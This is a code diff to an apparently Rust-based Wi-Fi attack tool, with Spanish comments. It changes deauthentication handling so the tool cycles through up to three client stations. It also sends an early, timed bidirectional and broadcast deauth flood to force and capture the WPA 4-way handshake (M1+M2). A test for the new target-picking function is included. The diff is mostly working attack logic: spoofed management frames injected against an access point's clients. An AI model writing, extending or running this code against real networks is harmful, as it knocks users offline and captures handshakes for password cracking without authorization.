@@ -332,6 +332,17 @@ fn target_m1_m2_observed(m1_client: u32, m2_client: u32) -> bool {
     m1_client > 0 && m2_client > 0
 }
 
+/// 1.0.108: candidatos a atacar en orden (ya ordenados por nº de tramas):
+/// el forzado si lo hay; si no, hasta 3. Antes solo el #1: si era un STA
+/// dormido o con MAC aleatorizada, el intento se quemaba sin probar al
+/// cliente real que también estaba en la lista.
+fn pick_targets(cands: &[([u8; 6], u32)], forced: Option<[u8; 6]>) -> Vec<([u8; 6], u32)> {
+    if let Some(m) = forced {
+        return vec![(m, cands.iter().find(|(c, _)| *c == m).map(|e| e.1).unwrap_or(0))];
+    }
+    cands.iter().take(3).copied().collect()
+}
+
 /// (tipo EAPOL, keyinfo) de una trama 802.11 data completa, si lleva EAPOL-Key.
 /// Header calculado por FC: QoS +2, ToDS+FromDS +6, Order +4.
 fn eapol_key(f: &[u8], fc: u16) -> Option<(u8, u16)> {
@@ -1641,21 +1652,27 @@ fn main() {
         for (m, c) in cands.iter().take(5) {
             println!("  client {} frames={c}", mac_str(m));
         }
-        let client = if let Some(m) = forced_client {
+        // 1.0.108 multi-candidato: hasta 3 clientes en orden de tramas
+        // (antes solo el #1); se para en cuanto uno da pareja M1+M2.
+        let targets = pick_targets(&cands, forced_client);
+        if targets.is_empty() {
+            println!("AIC_DEAUTH_CLIENT_RESULT no client found: {ap_frames} tramas del AP en {freq} MHz, 0 clientes");
+            if ap_frames == 0 {
+                println!("  DIAGNOSTICO: el AP no se ve en {freq} MHz (banda {band}); ese BSSID puede pertenecer a la otra banda del mismo SSID o el canal es incorrecto.");
+            } else {
+                println!("  DIAGNOSTICO: el AP se ve pero sin clientes asociados/trafico; acerca un cliente o espera actividad.");
+            }
+            return;
+        }
+        if let Some(m) = forced_client {
             println!("AIC_DEAUTH_CLIENT using forced client {}", mac_str(&m));
-            m
-        } else {
-            let Some((m, _)) = cands.first().copied() else {
-                println!("AIC_DEAUTH_CLIENT_RESULT no client found: {ap_frames} tramas del AP en {freq} MHz, 0 clientes");
-                if ap_frames == 0 {
-                    println!("  DIAGNOSTICO: el AP no se ve en {freq} MHz (banda {band}); ese BSSID puede pertenecer a la otra banda del mismo SSID o el canal es incorrecto.");
-                } else {
-                    println!("  DIAGNOSTICO: el AP se ve pero sin clientes asociados/trafico; acerca un cliente o espera actividad.");
-                }
-                return;
-            };
-            m
-        };
+        }
+        let mfpr = rsn_ie.as_deref().and_then(rsn_caps).map(|c| c & 0x0040 != 0).unwrap_or(false);
+        for (ci, (client_t, cand_frames)) in targets.iter().enumerate() {
+        let client = *client_t;
+        if targets.len() > 1 {
+            println!("AIC_DEAUTH_CLIENT candidato {}/{}: {} (frames={})", ci + 1, targets.len(), mac_str(&client), cand_frames);
+        }
 
         // 2) deauth + observacion EN CICLOS. Un unico deauth seguido de una
         //    ventana corta puede quedarse en "M1 sin M2": el AP reintenta el
@@ -1762,6 +1779,7 @@ fn main() {
         };
 
         let mut rxst = RxStats::default();
+        let mut flood_sent = 0u32; // 1.0.108: acumulado por cliente (flood temprano)
         let (mut txdone, mut sent) = (0u32, 0u32);
         let max_cycles: u32 = 3;
         let mut cycles = 0u32;
@@ -1778,6 +1796,34 @@ fn main() {
             }
             println!("AIC_DEAUTH_CLIENT ciclo {cycles}/{max_cycles}: assoc={} data={} eapol={} m1={} m2={} m1_client={} m2_client={}",
                 rxst.assoc_req, rxst.data_after, rxst.eapol, rxst.m1, rxst.m2, rxst.m1_client, rxst.m2_client);
+            // 1.0.108 flood TEMPRANO tras el ciclo 1 (antes solo al final,
+            // tras 3 ciclos: con móviles que ignoran el deauth puntual se
+            // quemaba toda la ventana). Mismo flood bidireccional medido;
+            // con MFPR=1 el deauth sin protección se ignora y se dice claro.
+            if cycles == 1 && !target_m1_m2_observed(rxst.m1_client, rxst.m2_client) {
+                if mfpr {
+                    println!("  PMF obligatorio (MFPR=1): el deauth sin proteccion se ignora; el 4-way no se puede forzar por deauth.");
+                } else if rxst.data_after > 0 {
+                    println!("AIC_DEAUTH_CLIENT sin M2 del cliente tras ciclo 1: flood bidireccional temprano (AP->STA, STA->AP, broadcast)");
+                    let f_ap2cli = build_aic_mgmt_frame(0x00C0, client, bssid, bssid, &reason.to_le_bytes());
+                    let f_cli2ap = build_aic_mgmt_frame(0x00C0, bssid, client, bssid, &reason.to_le_bytes());
+                    let f_bcast  = build_aic_mgmt_frame(0x00C0, [0xff; 6], bssid, bssid, &reason.to_le_bytes());
+                    let bstatus = AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ;
+                    let flood_end = Instant::now() + Duration::from_secs(6);
+                    while Instant::now() < flood_end {
+                        for fr in [&f_ap2cli, &f_cli2ap, &f_bcast] {
+                            let pkt = build_aic_data_packet(fr, vif, 0xFF, bstatus, TXU_CNTRL_MGMT);
+                            if send_aic_data(&h, &pkt, false).is_ok() { flood_sent += 1; }
+                        }
+                        drain_rx(&h, &mut db, &mut pcap, &mut rxst, 120);
+                    }
+                    println!("AIC_DEAUTH_CLIENT flood sent={flood_sent} assoc={} eapol={} m1={} m2={} m2_cliente={} m3={}",
+                        rxst.assoc_req, rxst.eapol, rxst.m1, rxst.m2, rxst.m2_client, rxst.m3);
+                    if !target_m1_m2_observed(rxst.m1_client, rxst.m2_client) {
+                        drain_rx(&h, &mut db, &mut pcap, &mut rxst, 8_000);
+                    }
+                }
+            }
             if target_m1_m2_observed(rxst.m1_client, rxst.m2_client) || cycles >= max_cycles { break; }
             // Sin evidencia de que el cliente siga por aqui, no insistir.
             if rxst.m1 == 0 && rxst.assoc_req == 0 && rxst.data_after == 0 {
@@ -1786,39 +1832,9 @@ fn main() {
             }
         }
 
-        // 3b) FLOOD bidireccional (medido 2026-12-04: 5 GHz/moviles) si aun no
-        //     hay M2 DEL CLIENTE. Antes se exigia `eapol == 0`: bastaba un M1 de
-        //     OTRO cliente para saltarse el flood justo en el caso "M1 sin M2".
-        //     Con MFPR=1 (PMF obligatorio) el deauth sin proteccion se ignora:
-        //     se dice claro en vez de fingir que el flood deberia funcionar.
-        let mut flood_sent = 0u32;
-        if !target_m1_m2_observed(rxst.m1_client, rxst.m2_client) && rxst.data_after > 0 {
-            let mfpr = rsn_ie.as_deref().and_then(rsn_caps).map(|c| c & 0x0040 != 0).unwrap_or(false);
-            if mfpr {
-                println!("  PMF obligatorio (MFPR=1): el deauth sin proteccion se ignora; el 4-way no se puede forzar por deauth.");
-            } else {
-                println!("AIC_DEAUTH_CLIENT sin M2 del cliente: flood bidireccional (AP->STA, STA->AP, broadcast)");
-                let f_ap2cli = build_aic_mgmt_frame(0x00C0, client, bssid, bssid, &reason.to_le_bytes());
-                let f_cli2ap = build_aic_mgmt_frame(0x00C0, bssid, client, bssid, &reason.to_le_bytes());
-                let f_bcast  = build_aic_mgmt_frame(0x00C0, [0xff; 6], bssid, bssid, &reason.to_le_bytes());
-                let bstatus = AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ;
-                let flood_end = Instant::now() + Duration::from_secs(6);
-                while Instant::now() < flood_end {
-                    for fr in [&f_ap2cli, &f_cli2ap, &f_bcast] {
-                        let pkt = build_aic_data_packet(fr, vif, 0xFF, bstatus, TXU_CNTRL_MGMT);
-                        if send_aic_data(&h, &pkt, false).is_ok() { flood_sent += 1; }
-                    }
-                    drain_rx(&h, &mut db, &mut pcap, &mut rxst, 120);
-                }
-                println!("AIC_DEAUTH_CLIENT flood sent={flood_sent} assoc={} eapol={} m1={} m2={} m2_cliente={} m3={}",
-                    rxst.assoc_req, rxst.eapol, rxst.m1, rxst.m2, rxst.m2_client, rxst.m3);
-                // cola extra: el 4-way llega justo tras la reasociacion. Solo se
-                // salta si ya tenemos M2 del cliente (pareja completa).
-                if !target_m1_m2_observed(rxst.m1_client, rxst.m2_client) {
-                    drain_rx(&h, &mut db, &mut pcap, &mut rxst, 8_000);
-                }
-            }
-        }
+        // 3b) El flood bidireccional va ahora TEMPRANO, tras el ciclo 1
+        // (1.0.108): en el caso medido (móviles 5 GHz) el deauth puntual
+        // no basta y esperar a 3 ciclos quemaba la ventana sin M2.
         // 3c) cola extra SIN flood: si hubo M1 pero no el M2 del cliente
         //     (4-way incompleto), dar una ventana corta por si el M2 llega o se
         //     retransmite unos segundos despues. No se repite si el flood ya
@@ -1844,7 +1860,8 @@ fn main() {
         } else if sent > 0 {
             println!("deauth enviado ({sent}, txdone={txdone}) pero el cliente sigue con datos en {}s (posible PMF o rate)", observe_secs);
         }
-        return;
+        if pair_client { break; }
+        } // 1.0.108: fin del bucle de candidatos (hasta 3; para al lograr M1+M2)
     }
     // Diagnostico RSN/PMF del AP: lee el RSN IE del beacon/probe response.
     if md == "aic_rsn" {
@@ -2482,7 +2499,7 @@ mod tests {
         build_aic_deauth_frame, build_aic_probe_req, build_aic_action_frame, parse_mac,
         TXU_CNTRL_MGMT, TXU_CNTRL_MGMT_ROBUST, AIC_HWQ_VO, AIC_TXSTATUS_FIXED_RATE,
         AIC_TXSTATUS_NEED_CFM, AIC_RATE_6M_20MHZ, parse_aic_tx_cfm, MON_M,
-        rsn_caps, rsn_akms, eapol_key_kind, target_m1_m2_observed, peer_candidate,
+        rsn_caps, rsn_akms, eapol_key_kind, target_m1_m2_observed, peer_candidate, pick_targets,
         rx_frames, urb_packet_at, RX_HRL,
     };
 
@@ -2846,6 +2863,29 @@ mod tests {
         assert_eq!(eapol_key_kind(0x13ca), (false, false, true));
         // 0x0008 (Key Type) NO convierte un M1 en M3 (bug historico).
         assert_eq!(eapol_key_kind(0x008a | 0x0008), (true, false, false));
+    }
+
+    #[test]
+    fn pick_targets_tries_up_to_three_in_order() {
+        // 1.0.108: sin forzado, hasta 3 candidatos en orden de tramas.
+        let cands: Vec<([u8; 6], u32)> = vec![
+            ([1, 2, 3, 4, 5, 6], 90),
+            ([7, 8, 9, 10, 11, 12], 40),
+            ([13, 14, 15, 16, 17, 18], 9),
+            ([19, 20, 21, 22, 23, 24], 1),
+        ];
+        let t = pick_targets(&cands, None);
+        assert_eq!(t.len(), 3);
+        assert_eq!(t[0].0, [1, 2, 3, 4, 5, 6]);
+        assert_eq!(t[2].1, 9);
+        // forzado: solo ese, con su contador real si está en la lista
+        let t = pick_targets(&cands, Some([7, 8, 9, 10, 11, 12]));
+        assert_eq!(t, vec![([7, 8, 9, 10, 11, 12], 40)]);
+        // forzado ausente de la lista: contador 0, igualmente se ataca
+        let t = pick_targets(&cands, Some([99; 6]));
+        assert_eq!(t, vec![([99; 6], 0)]);
+        // sin candidatos ni forzado: nada que atacar
+        assert!(pick_targets(&[], None).is_empty());
     }
 
     #[test]
